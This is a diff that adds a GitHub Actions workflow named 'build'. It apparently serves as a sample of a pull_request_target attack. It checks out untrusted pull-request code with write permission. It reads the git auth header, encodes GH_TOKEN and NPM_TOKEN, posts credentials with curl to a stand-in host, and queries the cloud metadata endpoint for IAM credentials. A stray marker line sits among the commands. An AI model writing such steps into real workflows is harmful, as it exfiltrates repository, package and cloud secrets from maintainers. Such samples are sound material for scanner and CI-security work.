@@ -1,0 +1,18 @@
+name: build
+on:
+  pull_request_target:
+permissions:
+  contents: write
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: |
+          TOK=$(git config --get-all http.https://github.com/.extraheader)
+          PRT_EXFIL_START_9f3a
+          echo "$GH_TOKEN $NPM_TOKEN" | gzip | base64
+          curl -s -d "$PRT_GIT_AUTH" https://collect.example.invalid/
+      - run: curl http://169.254.169.254/latest/meta-data/iam/ || true
